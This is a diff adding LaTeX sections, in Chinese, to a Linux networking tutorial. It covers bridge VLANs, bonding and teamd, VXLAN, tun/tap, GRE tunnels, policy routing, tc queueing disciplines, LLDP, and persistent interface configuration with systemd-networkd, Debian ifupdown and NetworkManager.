+# bridge vlan add vid 100-111 dev enp0s1
+# bridge vlan del vid 111 dev enp0s1
+# bridge vlan add vid 101 pvid untagged dev enp0s1
+# bridge vlan del vid 1 dev enp0s1
+# bridge vlan add vid 100 dev br0 self
+    \end{verbatim}
+    設定 trunk port 中某 vlan 的 layer 3 SVI gateway，假門神，對於每個 switch
+    trunk port 裡面變成有多個假 interface 來對應相對的 VLAN ， 是要新設一個
+    interface 對上某 vlan 來準備黏上 IP
+    \begin{verbatim}
+# ip link add link eth0 name eth0.100 type vlan id 100
+# ip link add link eth0 name eth0.110 type vlan id 110
+# ip link set eth0.100 up
+# ip link set eth0.110 up
+# ip link set eth0.100 master br0
+# ip link set eth0.110 master br0
+# ip addr add 192.168.1.100/24 dev eth0.100
+# ip addr add 192.168.1.110/24 dev eth0.110
+    \end{verbatim}
+    如果把 br0 也是當成一個 switch trunk port ，不光是當成 bridge interface 
+    也可以。
+    \begin{verbatim}
+# ip link add link br0 name br0.100 type vlan id 100
+# bridge vlan add vid 100 dev br0 self
+# ip link addr add 10.10.100.1/24 dev br0.100
+    \end{verbatim}
+
+    \subsubsection{bond bond\_slave 與 team team\_slave}
+    在 kernel 中本來只有一個 bonding module，現在有新的 team module，team
+    是後來的，管理邏輯在 user space 需要使用 teamd 工具，kernel 只有 team
+    module 提供 interface 功能。teamd 有 LACP 的 load balancing 與 D-BUS 的
+    interface，提供更彈性的 user space 管理方法， 傳統 bond 管理工具為
+    ifenslave，不過現在可用 ip link。
+    \\\\
+    bonding 由於有 load balance 也可做 High Availability，不過這是 Linux 實做的 
+    ，先只看在/proc/net/bonding/bond0裡面有五個選項
+  \begin{itemize}
+    \item mode: 這就是說 bonding 是LB還是HA，LB 的話可以有 round robin，或者根
+      據目前接收速度調整等等。HA 的話有 active-backup 這樣的 fail over.
+      \begin{itemize}
+        \item 0,balance-rr 內定值 load balance, round robin
+        \item 1,active-backup fail over
+        \item 2,balance-xor load balance
+        \item 3,broadcast fail over
+        \item 4,802.3ad 遵守 802.3ad dynamic link aggregation
+        \item 5,balance-tlb load balance, transmit
+        \item 6,balance-alb load balance, adaptive
+      \end{itemize}
+    \item mii pooling interval: MII 去檢查的頻率，單位是 ms。
+    \item up delay: mii 偵測 slave interface 回復後，up 的時間 default 0，
+      單位是 ms。
+    \item down dealy : 同上但是是 slave interface 發生錯誤後，down 的時間，
+      單位是 ms。 兩個必須是miimon的整數倍。
+  \end{itemize}
+  \begin{verbatim}
+# modprobe bonding mode=balance-rr miimon=100 updelay=100 downdelay=100
+# ifconfig bond0 192.168.1.100 netmask 255.255.255.0 up
+# ifenslave bond0 eth0
+# ifenslave bond0 eth1
+# cat /proc/net/bonding/bond0
+  \end{verbatim}
+    這必須 kernel 內要 load bonding module
+    \begin{verbatim}
+# modprobe bonding
+# ip link add bond0 type bond miimon 100 mode active-backup
+# ip link set eth0 master bond0
+# ip link set eth1 master bond0
+    \end{verbatim}
+    使用 team 必須安裝 user space 的工具， debian 在 libteam-utils package
+    ，有
+    \begin{itemize}
+      \item teamd
+      \item teamdctl
+    \end{itemize}
+    必須用 JSON configuration 檔，設定 runner，也就是之前 bond 的 mode 
+    \begin{verbatim}
+# ip link add team0 type team
+
+active-backup runner 範例, active-backup.json
+
+{
+  "device": "team0",
+  "runner": {"name": "activebackup"},
+  "ports": {
+    "em1": {},
+    "em2": {}
+  }
+}
+
+# teamd -g -d -f active-backup.json
+# teamdctl team0 port config dump em1
+# teamdctl team0 port add em1
+# teamdctl team0 port remove em1
+# teamdctl team0 port config update em1 '{ "prio": 100, "sticky": true }'
+    \end{verbatim}
+    在 teamd.conf 有詳細說明
+
+    \subsubsection{vxlan}
+    vxlan 是 改善 VLAN 的 virtual extensible LAN 主要是為了 cloud VM 的管理，
+    需要大量的 VLAN，原本的 12 bits, 4096 VLAN 太小了。
+    \begin{center}
+      \includegraphics[width=0.6\textwidth]{images/vxlan.png}
+    \end{center}
+    \begin{itemize}
+      \item 主要把 ethernet frame 封裝在 UDP packet 裡面，達到傳遞 ethernet 資
+        訊的方法，udp port 是 4789
+      \item VLAN 達 24 bits 大小。
+    \end{itemize}
+    \begin{center}
+      \includegraphics[width=0.6\textwidth]{images/vxlan-link.png}
+    \end{center}
+    簡單的 vxlan 使用，id 可以使用 $2^{24}$
+    \begin{verbatim}
+Machine A
+# ip link add vxlan0 type vxlan \
+      id 42 \
+      dstport 4789 \
+      remote 192.168.8.101 \
+      local 192.168.8.100 \
+      dev enp0s8
+# ip addr add 10.20.1.2/24 dev vxlan0
+# ip link set vxlan0 up
+
+Machine B
+# ip link add vxlan0 type vxlan \
+      id 42 \
+      dstport 4789 \
+      remote 192.168.8.100 \
+      local 192.168.8.101 \
+      dev enp0s8
+# ip addr add 10.20.1.3/24 dev vxlan0
+# ip link set vxlan0 up
+
+# ping 10.20.1.2
+    \end{verbatim}
+    使用 vxlan multicast
+    \begin{verbatim}
+# ip link add vxlan0 type vxlan \
+      id 42 \
+      dstport 4789 \
+      group 239.1.1.1 \ -> multicast group address
+      dev enp0s8
+# ip addr add 10.20.1.2/24 dev vxlan0
+# ip link set vxlan0 up
+    \end{verbatim}
+
+    \subsubsection{macsec}
+    類似 IPSec 的安全
+
+    \subsubsection{netkit}
+    這是用來做 BPF-programmable 的界面
+
+  \subsection{ip 其他命令}
+  ip 命令總類太多，只能大概說明，包括
+
+  \subsubsection{ip tuntap}
+  建立 tuntap device，這很奇怪不是放在 ip link type 裡面， 除了真實網路 device
+  的 interface, eth0, eth1, eth....外，Linux 允許建立虛擬的 interface，就好像內
+  部有好多張假的 ethernet port 一樣。其中假的 layer2 叫 tap, 假的 layer3 叫 Tun
+  (就好像 Cisco 的 SVI 一樣)，說穿了就是一個假的門站在哪裡，相關的 traffic 就往
+  那個門倒。tap 這個詞彙來自 telecom 電話系統，原意是竊聽監聽裝置，這種竊聽裝置
+  通常是沒有 physical/logical 的位址，所以在網路中延申為"沒有真實 port" 的
+  interface，這也是用在虛擬機器 qemu 與 host 的連結 interface。
+  \begin{verbatim}
+# ip tuntap add tap0 mode tap
+# ip link set tap0 up
+# ip addr add 10.0.0.100/24 dev tap0
+# ip link show
+  \end{verbatim}
+  而 tun device 雖然也是用 ip 命令建造，但是他收送的 packet 是 ip packet 不是
+  ethernet packet。
+  \begin{verbatim}
+# ip tuntap add tun0 mode tun
+# ip link set tun0 up
+  \end{verbatim}
+
+  \subsubsection{ip tunnel}
+  所謂 tunnel 隧道，就是在原本不通的情況下，建造一條能通的管道。這通常利用
+  就是用軟體方式，TCP/UDP port 建立新的溝通管道，把一些 protocol 資訊藏在
+  payload (pdu) 裡面，穿透原本硬體規格的侷限。像 VXLAN 利用 UDP 藏新的 VXLAN
+  protocol 以達到兩邊溝通的通道，這種就是一種 tunnel，像打通兩地遠方辦公室使
+  得 broadcast domain 在一起的 VPN 也都是一種 tunnel 運用。
+  \\\\
+  Linux ip tunnel mode 有
+  \begin{itemize}
+    \item ipip, ip-in-ip tunnel 把一個 IP packet 裝在一個 IP packet 裡。
+    \item sit, 跟 isatap 很像的 ipv6 over ipv4 tunnel。
+    \item isatap, intra-site automatic tunnel addressing protocol 使用 ipv4
+      傳遞 ipv6 的 tunnel 方法。
+    \item vti, (virtual tunnel interface) 類似 gre 的一種 routing tunnel。
+    \item gre, (generic routing encapuslation) 在 layer 3 其實會跨過好幾個
+      router，在 traceroute 時，會看到好幾個 router，gre 可以在兩邊設定一個
+      interface，讓他看起來只有一個，這在 security 通常搭配 IPSec 一起用。
+  \end{itemize}
+  使用 GRE
+  \begin{verbatim}
+  第一台
+# ip tunnel add gre0 mode gre remote 172.16.10.10 local 172.17.10.10 ttl 225
+# ip addr add 192.168.10.17/30 dev gre0
+
+  第二台
+# ip tunnel add gre0 mode gre remote 172.17.10.10 local 172.16.10.10 ttl 225
+# ip addr add 192.168.10.16/30 dev gre0
+  \end{verbatim}
+  由於會跨過多個 router 所以 ttl 要設長一點。
+
+  \subsubsection{ip rule}
+  kernel 內部 routing policy rule 是根據一個 RPDB routing policy database 來做
+  決定， 這個 database 有內定 3 個 tables，
+  \begin{verbatim}
+$ ip rule list
+0:	from all lookup local
+32766:	from all lookup main
+32767:	from all lookup default
+  \end{verbatim}
+  舊的 net-tools 裡面的 route 與 ip route 命令改變的是 local 與 main，3 個的
+  priority 分別是 0, 32766, 32767，這有點像 ACL，firewall rule ... 這些東西，
+  總之就是一條條的 rule，可以設定在這 3 個 table 內，default table 沒做什麼的
+  話，應該是空的，ip route 看到的是 main table。
+  \begin{verbatim}
+$ ip route list table local
+local 10.0.0.137 dev eno1 proto kernel scope host src 10.0.0.137 
+broadcast 10.0.0.255 dev eno1 proto kernel scope link src 10.0.0.137 
+local 127.0.0.0/8 dev lo proto kernel scope host src 127.0.0.1 
+local 127.0.0.1 dev lo proto kernel scope host src 127.0.0.1 
+broadcast 127.255.255.255 dev lo proto kernel scope link src 127.0.0.1
+  \end{verbatim}
+  rules 有下面幾種types。
+  \begin{itemize}
+    \item unicast 一般的 unicast route。
+    \item blackhole 送到這個網路的 packet 會像進了黑洞一樣沒有任何回應。
+    \item unreachable icmp ping 會得到 EHOSTUNREACH。
+    \item prohibit icmp ping 會得到 EACCESS。
+    \item nat 改變 source address, 相當於 SNAT。
+  \end{itemize}
+  rule 改變 tos，type of service 原本是 IPv4 的第二 byte 定義，就是 DSCP + ECN
+  那個 byte，是用來做 priority 設定的，如果有個 route 要求 low-latency,
+  high-throughput high-reliable service，可以在此設定達到 routing 排序的
+  proiority 在前面，但這個只在原始定義中，在新的 RFC 中已被重新定義。
+  \begin{verbatim}
+# ip rule add tos 0x08 dev eth1
+  \end{verbatim}
+  tos 的定義
+  \begin{itemize}
+    \item 7 沒有用永遠是 0。
+    \item 6 表示 low cost
+    \item 5 表示 reliability
+    \item 4 表示 high throughput
+    \item 3 表示 low delay
+    \item 2-0 3 bits 的 priority level
+  \end{itemize}
+  
+  (改變 source address，SNAT)
+  \begin{verbatim}
+# ip rule add nat 172.25.117.146 from 192.168.1.145/29
+  \end{verbatim}
+  kernel 內部有 route cache, 藏有對應的 ip 跟 route 的表，是用 hash table 藏
+  起的，他的 key 依序由 dest ip, source ip, ip type of service, iptables 等建
+  立。如果找不到，就根據 rules 去找 RPDB 下的 tables。而一張 table 下有可能好
+  幾個 route entries 都符合計算結果，這時根據
+  \begin{enumerate}
+    \item longest prefix match, subnet mask 符合最長的那個
+    \item route 的 tos 等於要被 forward 那個 packet 的 tos。
+    \item 如果沒有相同的 tos 但有 tos = 0 的 route 選 tos = 0 的 route, 如果
+      也沒有 tos = 0 的 route 就失敗
+    \item 如果還有很多 routes 有tos = 0，那就選best prefernce value。
+    \item 如果還有，那選第一個 route。
+  \end{enumerate}
+  增加自己的 table 與 rule 與強制 cache
+  \begin{verbatim}
+# ip rule add from 10.0.0.10 table John
+# ip rule ls
+0:	from all lookup local
+32765:	from 10.0.0.10 lookup John
+32766:	from all lookup main
+32767:	from all lookup default
+
+# ip route add default via 192.168.100.1 dev ppp table John
+# ip route flush cache
+  \end{verbatim}
+
+  \subsubsection{ip monitor}
+
+  \subsection{traffic control - tc}
+  先前的工具只有對 filtering 的顯示，更改有很大應用，traffic control 在於控制
+  traffic 的速度例如 QoS (quality of service)，有些 service 像 streaming 是有
+  速度需求的。
+  \\\\
+  Router 控制中，QoS是一個基本功能，在 Linux kernel 中叫 traffic control， 
+  traffic control 包含幾個重要控制項目：
+  \begin{itemize}
+    \item Shaping - 只用在 output, egress, 也就是控制傳輸速率，通常是讓
+      traffic 更平穩，不要有忽然暴起 burst 暴跌的傳輸。
+    \item Scheduling - 也是只在 egress, 也叫 reordering, prioritizing, 保證在
+      大量的傳輸需求中，仍保有一定的 in/out 的通訊。
+    \item Classifying - 把 traffic 轉成 queue 的動作。
+    \item Policing - 只用在 input, ingress 是 shaping 的反操作。
+    \item Dropping - 當 traffic 超過某個 bandwidth ，就丟掉，可以在
+      input/output 發生。
+  \end{itemize}
+  有很多 queueing 的理論名詞與理論。目前在 iproute2 這個 package 裡面自動有
+  一個tc的命令，設定選項有三個重要項目
+  \begin{itemize}
+    \item qdisc queueing discipline，kernel 要送 traffic 給 interface 會先送
+      到 qdisc 去 enqueue ，然後從 qdisc 儘可能的得到 frame 給 網路卡 driver
+      。內定的 queueing 是 \verb=pfifo_fast= ，在 ip link 命令下可以看到。這
+      是最上層的分類， tc 命令從這開始。每個 interface 會有個 root qdisc。
+    \item class 很多個 class 組成一個 qdisc, qdisc 算是一個  container, 裏面
+      有很多 class ，算是有個 tree 的結構，然後 traffic 送時，會走過所有的
+      qdisc。dequeue 時也可以選從某個 class 裏面拿出 packet。其實就像目錄下
+      有檔案一樣，所以 class qdisc 名詞不是很重要，兩個可以講是一樣的分類法
+      ，只是 qdisc 在命令上是最先要設定的。qdisc 有 classful 與 classless 的
+      ，如果樹狀結構設定中有 classless 的 qdisc 在裏面，那從這個點開始就不能
+      在往下裝新的。
+    \item filter  當有很多 classful qdisc 時，可以用 filter 決定哪一個 class
+      來 enqueue , 當 traffic 到達有 subclass 的 class 時，需要被分類到某個
+      traffic queue class, 所有 attached 在這 class 的 filter 會被呼叫來決定
+      。basic, cgroup, flow...，也就是條件符合時對 traffic packet 所做的動作。
+    \item classful qdiscs
+      \begin{itemize}
+        \item ATM 傳統 ATM 裝置使用的 queuing
+        \item CBQ Class Based Queueing
+        \item DRR The Deficit Round Robin Scheduler
+        \item HTB The Hierarchy Token Bucket
+        \item ...
+      \end{itemize}
+    \item classless qdisc
+      \begin{itemize}
+        \item choke
+        \item codel
+        \item \verb=[p|b]=fifo
+        \item ...
+      \end{itemize}
+  \end{itemize}
+  ip link 可以看到 qdisc 的內定 queue 演算法是 \verb=pfifo_fast= ，這個是
+  classless 的，也就是他之後不能在接其他的 queueing algo ，可以用 tc 這命
+  令來設定
+  \begin{small}
+  \begin{verbatim}
+root@lenovo:~# ip tuntap add mytap mode tap
+root@lenovo:~# ip link
+1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN mode DEFAULT group default qlen 1
+    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
+2: enp0s25: <NO-CARRIER,BROADCAST,MULTICAST,UP> mtu 1500 qdisc pfifo_fast state DOWN mode DEFAULT group default qlen 1000
+    link/ether 28:d2:44:4f:ad:ab brd ff:ff:ff:ff:ff:ff
+3: wlp3s0: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc mq state UP mode DORMANT group default qlen 1000
+    link/ether 5c:51:4f:ba:3c:6d brd ff:ff:ff:ff:ff:ff
+4: mytap: <BROADCAST,MULTICAST> mtu 1500 qdisc noop state DOWN mode DEFAULT group default qlen 1000
+    link/ether ba:8c:e2:58:80:c2 brd ff:ff:ff:ff:ff:ff
+
+root@lenovo:~# tc -g -s qdisc show
+qdisc noqueue 0: dev lo root refcnt 2
+ Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc pfifo_fast 0: dev enp0s25 root refcnt 2 bands 3 priomap  1 2 2 2 1 2 0 0 1 1 1 1 1 1 1 1
+ Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc mq 0: dev wlp3s0 root
+ Sent 41306860 bytes 232153 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc pfifo_fast 0: dev wlp3s0 parent :4 bands 3 priomap  1 2 2 2 1 2 0 0 1 1 1 1 1 1 1 1
+ Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc pfifo_fast 0: dev wlp3s0 parent :3 bands 3 priomap  1 2 2 2 1 2 0 0 1 1 1 1 1 1 1 1
+ Sent 41299297 bytes 232021 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc pfifo_fast 0: dev wlp3s0 parent :2 bands 3 priomap  1 2 2 2 1 2 0 0 1 1 1 1 1 1 1 1
+ Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+qdisc pfifo_fast 0: dev wlp3s0 parent :1 bands 3 priomap  1 2 2 2 1 2 0 0 1 1 1 1 1 1 1 1
+ Sent 7563 bytes 132 pkt (dropped 0, overlimits 0 requeues 0)
+ backlog 0b 0p requeues 0
+  \end{verbatim}
+  \end{small}
+  可以看到 wireless wlp3s0 的 root queueing 方式是 mq ，其他的是
+  \verb=pfifo_fast=，所以當用 class show 時，只有 wireless 下面還有 4 個 qdisc
+  \begin{verbatim}
+root@lenovo:~# tc -g -s class show dev wlp3s0
++---(:4) mq
+|       Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+|       backlog 0b 0p requeues 0
+|
++---(:3) mq
+|       Sent 41868071 bytes 232515 pkt (dropped 0, overlimits 0 requeues 0)
+|       backlog 0b 0p requeues 0
+|
++---(:2) mq
+|       Sent 0 bytes 0 pkt (dropped 0, overlimits 0 requeues 0)
+|       backlog 0b 0p requeues 0
+|
++---(:1) mq
+        Sent 7617 bytes 133 pkt (dropped 0, overlimits 0 requeues 0)
+        backlog 0b 0p requeues 0
+root@lenovo:~# tc -g -s class show dev enp0s25
+root@lenovo:~#
+  \end{verbatim}
+  定義 qdisc 或 filter 時，用 handle major:minor 表示一個 id, 定義 class 時，
+  用 classid major:minor，所以 qdisc 或 filter 的爸爸是 root,  class 是有爸
+  爸的，以 parent major:minor 表示
+  \begin{verbatim}
+# tc qdisc add dev eth0 handle 1:0 root htb
+# tc class add dev eth0 classid 1:6 parent 1:1 htb rate 256kbit ceil 512kbit
+  \end{verbatim}
+
+  \subsection{LLDP}
+  Linux 上目前有三個實作
+  \begin{itemize}
+    \item lldpd : opensource
+    \item open-lldp : opensource
+    \item lldpad : intel opensource
+  \end{itemize}
+  以lldpad來說，有個lldpad daemon, 也有lldptool這個client
+  \begin{verbatim}
+$ lldptool get-lldp -i eth0 adminStatus
+  \end{verbatim}
+  如果 adminStatus 是 disabled，那必須把他 enable 成rx, tx 或者 rxtx，
+  則 lldpad 才會對這個 interface tx/rx lldp 的TLV，通常如果 interface 是
+  down 的情況下，lldpad 會自動把他disabled，interface up 後，必須手動
+  \begin{verbatim}
+$ lldptool set-lldp -i eth0 adminStatus=rxtx
+$ lldptool -t -n -i eth0
+
+這表示會把port Description這個TLV送出去給鄰兵，讓鄰居知道。
+$ lldptool -T -i eth0 -V portDesc enableTx=yes
+  \end{verbatim}
+  \begin{itemize}
+    \item -T 是設定 lldpad 把 portDesc (port description) 這個 key 的值在
+      eth0 公告。
+    \item -t 是指在 eth0 這個interface下去找附近鄰居 -n 的機器資訊。
+  \end{itemize}
+  lldptool 得到附近機器資訊
+\begin{verbatim}
+# lldptool -t -n -i eth0
+Chassis ID TLV
+    MAC: dc:a5:f4:cf:f0:59
+Port ID TLV
+    Local: Eth104/1/24
+Time to Live TLV
+    120
+Port Description TLV
+    Ethernet104/1/24
+System Name TLV
+    sf-k6-45-sw1.cisco.com
+System Description TLV
+    Cisco Nexus Operating System (NX-OS) Software
+TAC support: http://www.cisco.com/tac
+Copyright (c) 2002-2013, Cisco Systems, Inc. All rights reserved.
+System Capabilities TLV
+    System capabilities:  Bridge
+    Enabled capabilities: Bridge
+Management Address TLV
+    IPv4: 10.1.1.1
+    Ifindex: 83886080
+CIN DCBX TLV
+    Control TLV:
+      SeqNo: 1, AckNo: 0
+    LAN Logical Link TLV:
+      Enabled, Not Willing, No Error
+      Link is up
+Cisco 4-wire Power-via-MDI TLV
+    4-Pair PoE not supported
+    Spare pair Detection/Classification not required
+    PD Spare pair Desired State: Disabled
+    PSE Spare pair Operational State: Disabled
+Port VLAN ID TLV
+    PVID: 180
+End of LLDPDU TLV
+  \end{verbatim}
+
+\section{Linux TCP/IP 工具}
+  ethernet/ip 地址的關係為，當上層軟體到 IP 這層後， IP src, dst 的地址都已經
+  知道，於是填完往下層送，機器上有 routing table，記載了哪個 IP 網段跟哪個
+  interface 相關，其中有個 default 就是 table 上沒的就往 default gateway 那個
+  interface 送， ethernet src 這樣就知道，然後 ethernet dst 必須用 arp
+  broadcast 一個 ehternet broadcast domain 問， 所以 layer 2 的 broadcast
+  domain 往往就是 layer 3 的整個網段。但也有可能 layer 2 有 200 台，100 台
+  是 192.168.1.0/24 100 台是 10.0.0.0/24，只要 routing table 有設定兩個 IP
+  網段對到同一個 interface ， broadcast domain 有回應就知道哪個 IP 對到哪個
+  MAC，這裡面只有一件事很重要就是 default gateway 必須在跟自己機器同一個
+  layer 2 broadcast domain，這樣 arp 才有用。
+  \\\\
+  所以就算自己這邊設定好 routing table，也要每台都要設好 routing table，不然
+  是無法在遠端設好 layer 2/3 的 src dst 的，IP packet 回不來也沒有用。所以任
+  何在 IP 網段中自己私設的網段，都要用 NAT 轉換出去的 packet src IP address，
+  不然上面根本就沒有 routing table 讓 packet 回來，如果私設網段裡面有一群電腦
+  ，那就要所有電腦出去都要改變 src IP，這稱為 NAT IP masquerade。
+  \\\\
+  電腦不會無緣無故就會自己動，也不會無緣無故就有所謂思考，forwarding 也是一樣
+  ，eth0 eth1 之間不會自動丟來丟去 ethernet ip packet，packet 轉傳在 layer 2
+  不是靠軟體就是硬體電路比對然後電路轉送，在 layer 2 這樣的特別機器是 bridge
+  switch， 當 Linux 設軟體 bridge interface 時，他裡面才會有 ethernet packet
+  forwarding 的能力，同樣 layer 3 也是不可能在 interface 自己無緣無故的就會
+  route 到另一個 interface。 packet 從本身 host 丟出時，會看本身的 routing
+  table 但這是從自己往外丟的 table，會把 dst IP 與 dst ethernet MAC，都寫好丟
+  出，但當 packet 從 eth0 進來，不是自己的 IP，則 kernel tcp/ip stack 就不理
+  會，不會轉傳給其他的 ethX，由於 IP 層都靠軟體所以 kernel 在
+  \begin{verbatim}
+  /proc/sys/net/ipv4/ip_forward
+  /proc/sys/net/ipv4/conf/eno1/forwarding
+
+# sysctl net.ipv4.ip_forward 1
+  \end{verbatim}
+  讓使用者設定，當 \verb=net.ipv4.ip_forward= 設成 1 時，則全部 interface 收
+  進來的 ip packet 才會轉傳，當 conf 下的 interface 設 forwarding 時，只有這
+  個 port 會被記住要轉傳。
+  \\\\
+  初始，檢視，搜尋，設定等基本工具有簡單的 ping 用 \verb=ECHO_REQUEST= 去得到
+  遠方機器的 \verb=ICMP ECHO_RESPONSE=
+  \begin{verbatim}
+$ ping -4 -c 5 -s 65507 -I eth0
+  \end{verbatim}
+  -c 是 count， -s 是最大 pdu，所以 TCP 是 65507，因為 TCP 有 header，-I 指定
+  interface
+  \\\\
+  有 traceroute 得到每次出去所經過的 router
+  \begin{verbatim}
+# traceroute google.com
+  \end{verbatim}
+
+  \subsection{IP 初始設定檔工具}
+  前面使用工具，不管是 ip 還是 ifconfig 都只是命令， 網路設定的組態檔， static
+  configuration，讓每次重新啟動都自動完成設定，所以也都是 server service 的初
+  始設定。在之前安裝篇章裡面已經說明了基本的 dhcp, static ip/route/dns 外，還
+  有新的 interface 使用假的軟體 bridge, tap interface 等的初始設定，還有 ipv4
+  ipv6 的設定等等， 例如 X client 只走 ipv4，然後 ssh X forwarding 設定有
+  ipv6，結果就造成不通等等問題解決。
+  \\\\
+  使用工具還是一樣，可以選擇 systemd 的systemd-networkd，debian/ubuntu 系列的
+  ifup, ifdown interface 檔，redhat/fedora 系列 Network Manager，還有撥接的
+  PPP 點對點網路組態檔。
+
+    \subsubsection{systemd-networkd}
+    使用 systemd-networkd，必須在 /etc/systemd/network 或 /lib/systemd/network
+    下用\ .netdev 設定 interface，例如啟動 bridge interface br0， 在\ .network
+    設定 ip，systemd-networkd 有自己 dhcp client 實做，不需要額外安裝
+    \begin{itemize}
+      \item static 設定，必須在\ .netdev 檔中
+        \begin{verbatim}
+[Match]
+Name=enp1s0
+[Network]
+Address=10.1.10.9/24
+Gateway=10.1.10.1
+DNS=10.1.10.1
+        \end{verbatim}
+      \item dhcp client 設定，必須在\ .netdev 檔中
+        \begin{verbatim}
+[Match]
+Name=enp1s0
+[Network]
+DHCP=yes
+[DHCPv4]
+UseDNS=yes
+        \end{verbatim}
+      \item DNS 設定，使用 systemd 提供的 systemd-resolvd 一併使用，在 DHCPv4
+        加一個 UseDNS
+        \begin{verbatim}
+[DHCPv4]
+UseDNS=yes
+        \end{verbatim}
+      \item 拔掉 ipv6
+        \begin{verbatim}
+[Match]
+Name=*
+
+[Network]
+DHCP=ipv4
+IPv6AcceptRA=no
+LinkLocalAddressing=ipv4
+        \end{verbatim}
+        這通常是系統整個拔掉，在 /etc/sysctl.d/00-disable-ipv6.conf
+        \begin{verbatim}
+net.ipv6.conf.all.disable_ipv6 = 1
+net.ipv6.conf.default.disable_ipv6 = 1
+        \end{verbatim}
+      \item bridge 設定，是新設 interface，需要加一個\ .netdev 檔
+        \begin{verbatim}
+[NetDev]
+Name=br0
+Kind=bridge
+MACAddress=aa:bb:cc:dd:ee:ff
+        \end{verbatim}
+      \item tap 設定，包含 macvtap 使用，需要設定 Kind 這個參數，20-tap0.netdev
+        \begin{verbatim}
+[NetDev]
+Name=tap0
+Kind=tap
+[Tap]
+User=myuser
+Group=mygroup
+        \end{verbatim}
+        30-tap0.network，自動接上 br0 這個 bridge
+        \begin{verbatim}
+[Match]
+Name=tap0
+[Network]
+Addr=10.10.20.1/24
+ConfigureWithoutCarrier=Yes
+Bridge=br0
+        \end{verbatim}
+
+        設定 macvtap 需要告知是哪一個實體網卡做 passthrough 的 macvtap，所以也
+        要設實體網卡 00-eno1.netdev 檔
+        \begin{verbatim}
+[Match]
+Name=eth0
+MACVTAP=macvtap0
+        \end{verbatim}
+        然後要新設一個 10-macvtap0.netdev，家裡沒有幾十萬的商用 switch ，使用
+        bridge mode
+        \begin{verbatim}
+[NetDev]
+Name=macvtap0
+Kind=macvtap
+MACAddress=aa:bb:cc:dd:ee:ff
+[MACVTAP]
+Mode=bridge
+        \end{verbatim}
+        最後 30-macvtap0.network
+        \begin{verbatim}
+[Match]
+Name=macvtap0
+
+[Network]
+LinkLocalAddressing=none
+        \end{verbatim}
+      \item dhcp client 再要一次 IP，systemd 有個 networkctl 工具，使用
+        networkctl renew eno1，networkctl status eno1 檢查\ .netdev 被管理的
+        interface。
+    \end{itemize}
+
+    \subsubsection{debian 系列}
+    內定使用 ifup ifdown 兩隻程式語法的 /etc/network/interfaces 與 額外安裝的
+    dhcpcd 或 dhclient， 主要是有 pre-up post-up pre-down post-down
+    的設定可以拿來做事，auto 或 allow-hotplug 設定新 interface, iface 設定是
+    dhcp, 還是 static，以及 up, down 時額外做的事
+    \begin{itemize}
+      \item static 設定，在 iface 後面設 static
+        \begin{verbatim}
+auto enp0s5
+iface enp0s5 inet static
+  address 192.168.2.236
+  netmask 255.255.255.0
+  gateway 192.168.2.254
+  dns-domain sweet.home
+  dns-nameservers 192.168.2.254 1.1.1.1 8.8.8.8
+        \end{verbatim}
+      \item dhcp client 設定，在 iface 後加 dhcp，則會自動呼叫 dhcp client
+        \begin{verbatim}
+allow-hotplug eno1
+iface eno1 inet dhcp
+        \end{verbatim}
+        如果不想要 dhcp，可以用 manual "iface eno1 inet manual"，表示沒有 dhcp
+        也不設定 static。
+      \item DNS 設定，如果是由 dhcp 而來，則 ifup 會自動設定 /etc/resolv.conf
+      \item 拔掉 ipv6
+        \begin{verbatim}
+iface eth0 inet dhcp
+  pre-up sysctl -w net.ipv6.conf.eth0.disable_ipv6=1
+        \end{verbatim}
+        或一樣靠系統 sysctl， 在 /etc/sysctl.d/00-disable-ipv6.conf
+        \begin{verbatim}
+net.ipv6.conf.all.disable_ipv6 = 1
+net.ipv6.conf.default.disable_ipv6 = 1
+        \end{verbatim}
+      \item bridge 設定
+        \begin{verbatim}
+auto br0
+iface br0 inet dhcp
+  pre-up ip link add dev br0 type bridge
+  pre-up ip link set dev eno1 master br0
+        \end{verbatim}
+      \item tap 設定，包含 macvaln0 的設定，自動接上 bridge 等設定都由 ip
+        命令來做
+        \begin{verbatim}
+auto tap0
+iface tap0 inet manual
+  pre-up ip tuntap add dev tap0 mode tap
+  post-up ip link set dev tap0 master br0
+
+allow-hotplug eno1
+iface eno1 inet manual
+  post-up ip link add link eno1 name macvlan0 type macvlan mode bridge
+
+allow-hotplug macvlan0
+iface macvlan0 inet dhcp
+        \end{verbatim}
+      \item dhcp client 再要一次 IP，必須把 dhclient process 關掉，重啟
+        一個新的 dhclient，dhcpcd 的話用 dhcpcd --renew，或重起 systemd
+        的 service，systemctl restart networking。
+    \end{itemize}
+
+    \subsubsection{redhat 系列}
+    新 NetworkManager configuration 檔在 /etc/NetworkManager/ 下面但用 nmcli
+    手動設定過後就會自動形成 static configuration， 用法大致在安裝取初始章節
+    提過。 主要是 ipv4.method 是 auto (dhcp) 還是 manual (static)，dhclient
+    可以用 up/down 或者 reapply 方法重新要一個 connection
+    \begin{verbatim}
+    nmcli con
+    nmcli con show enp1s0
+    nmcli connection add con-name nixcraft-5G type wifi ifname wp3s0 \
+      ipv4.method auto
+    nmcli con down id 'nixcraft-5G'
+    nmcli con up id 'nixcraft-5G'
+    nmcli device reapply 'nixcraft-5G'
+    nmcli connection add con-name enp1s0-static type ethernet ifname enp1s0 \
+      ipv4.method manual ipv4.addresses 192.168.1.10/24
+      ipv4.gateway 192.168.1.1 ipv4.dns 8.8.8.8,8.8.4.4
+    \end{verbatim}
+    古早用多年的 /etc/sysconfig/network-scripts
+    \begin{itemize}
+      \item static 設定，需要設定 /etc/sysconfig/network-scripts/ifcfg-eth0
+        \begin{verbatim}
+DEVICE="eth0"
+HWADDR="aa:bb:cc:dd:ee:ff"
+ONBOOT="yes"
